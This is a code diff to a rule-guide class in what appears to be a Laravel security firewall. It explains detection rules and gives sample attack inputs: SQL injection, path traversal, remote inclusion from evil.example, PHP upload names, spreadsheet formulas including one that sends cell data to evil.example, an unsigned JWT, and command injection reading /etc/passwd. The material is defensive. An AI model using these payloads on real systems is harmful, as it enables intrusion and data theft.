@@ -71,6 +71,18 @@ final class RuleGuide
             'The attacker sends template syntax, hoping that the application compiles the value as a template (Blade::render(), Twig, Jinja…) instead of displaying it.',
             'E-mail or document templates edited in the application, with {{ … }} placeholders.',
         ],
+        'file_upload' => [
+            'The attacker uploads a file that the server would run if it ended up in a public directory: a few lines are enough to take control of the site. Validate the type with the mimes rule, store uploads outside public/ and let Laravel generate the name.',
+            'Applications that exchange source code: code hosting, training, technical support.',
+        ],
+        'formula' => [
+            'The attacker enters a formula instead of a text. Nothing happens on the site: the formula runs on the computer of the person who opens an Excel or CSV export of the data.',
+            'Applications that store spreadsheet formulas on purpose.',
+        ],
+        'token' => [
+            'The attacker writes their own session or API token, claiming any identity, hoping that the application does not check its signature.',
+            'None in general: a real token is always signed.',
+        ],
         'ssi' => [
             'The attacker sends a directive that a web server with server-side includes enabled runs when it serves the page.',
             'Almost none: technical content that quotes SSI directives.',
@@ -109,6 +121,7 @@ final class RuleGuide
         'SQLI-015' => ['A boolean operator followed by a comment, after a quote.', "' OR 1 --", 'Bypassing a login or an access check.'],
         'SQLI-016' => ['Several SQL keywords in the same value.', 'delete from users', 'Possible injection in a raw query. Broad rule: English text may match.'],
         'SQLI-017' => ['A long hexadecimal number, which some databases read as text.', '0x61646d696e61646d', 'Hiding a value from filters. Weak hint: hashes and identifiers may match.'],
+        'SQLI-018' => ['A value that starts with a condition or a query, without any quote.', 'or 1=1', 'Bypassing a filter or a login when the value is added to a query without quotes.'],
 
         // XSS
         'XSS-001' => ['A <script> tag.', '<script>alert(document.cookie)</script>', 'Stealing sessions, acting in the name of the visitor, displaying a fake login form.'],
@@ -134,6 +147,7 @@ final class RuleGuide
         'LFI-004' => ['A sensitive file of a Laravel application.', '/.env', 'Revealing APP_KEY and the database, mail and API credentials: full takeover.'],
         'LFI-005' => ['A single "../".', '../config', 'Leaving the intended directory. Weak hint: relative paths are common.'],
         'LFI-006' => ['A Windows share or system path.', '\\\\server\\c$\\windows', 'Reading files of a Windows server, or leaking its credentials to a remote share.'],
+        'LFI-007' => ['A system file whose path is written with a disguised separator.', 'etc%252fpasswd', 'Same as LFI-002; the disguise aims at getting past filters.'],
 
         // Remote file inclusion
         'RFI-001' => ['A remote script followed by "?", which cancels the extension added by the application.', 'http://evil.example/shell.txt?', "Running the attacker's code on the server."],
@@ -144,6 +158,7 @@ final class RuleGuide
         'RFI-006' => ['A Windows network path to another machine.', '\\\\evil.example\\share\\x.php', 'Loading a remote file, or leaking the credentials of a Windows server.'],
         'RFI-007' => ['A site that serves raw text, often used to host attack code.', 'https://pastebin.com/raw/abcd1234', 'Loading remote code. Links shared by developers may match.'],
         'RFI-008' => ['A link to a remote text file.', 'https://evil.example/notes.txt', 'Including remote code. Broad rule: ordinary links may match.'],
+        'RFI-009' => ['A link to a remote image that ends with "?".', 'https://evil.example/x.gif?', 'A script disguised as an image; the "?" neutralizes what the application adds after it. Ad trackers may match.'],
 
         // Command injection
         'CMD-001' => ['A shell separator (; | & or a line break) followed by a system command.', '127.0.0.1; cat /etc/passwd', 'Running commands on the server with the rights of PHP: data theft, malware, full takeover.'],
@@ -238,6 +253,20 @@ final class RuleGuide
         'PROBE-007' => ['The console of another product: Jenkins, Spring, Solr, router…', '/actuator/env', 'If the console is exposed: leaked secrets or control of the service.'],
         'PROBE-008' => ['An extension that Laravel does not use (ASP, JSP, CGI…).', '/login.aspx', 'None in general: a bot is trying attacks meant for other technologies.'],
         'PROBE-009' => ['A direct call to a PHP file other than index.php.', '/upload.php', 'Looking for a forgotten script or a web shell. Legacy pages may match.'],
+
+        'PROBE-010' => ['The address of Telescope, Horizon, Debugbar, Clockwork or Ignition, when that tool is not installed. An installed tool is never reported.', '/_debugbar/open', 'If a tool is left open in production: SQL queries, sessions, passwords and e-mails in plain sight.'],
+
+        // File uploads
+        'UPLOAD-001' => ['A file with an extension that a web server may run.', 'shell.php', 'If the file is stored in a public directory: full takeover of the site.'],
+        'UPLOAD-002' => ['An executable extension hidden before a harmless one.', 'photo.php.jpg', 'Getting past a check of the last extension; some server configurations run the file anyway.'],
+        'UPLOAD-003' => ['A file that changes the configuration of the web server or of PHP.', '.htaccess', 'Making the server run images as PHP, or opening a protected directory.'],
+
+        // Spreadsheet formulas
+        'CSV-001' => ['A formula that starts a program when the export is opened.', '=cmd|"/c calc"!A1', 'Running a program on the computer of an employee.'],
+        'CSV-002' => ['A formula that calls a remote address.', '=HYPERLINK("https://evil.example/?d="&A1,"Details")', 'Sending the content of the spreadsheet to the attacker, or a phishing link.'],
+
+        // Tokens
+        'JWT-001' => ['A JSON Web Token that announces no signature (alg: none).', 'eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiJ9.', 'Signing in as any user, if the application accepts the token.'],
 
         // Protocol
         'PROTO-001' => ['An HTTP method that is not in protocol.allowed_methods.', 'TRACE / HTTP/1.1', 'Getting around access rules, or reading headers through TRACE.'],
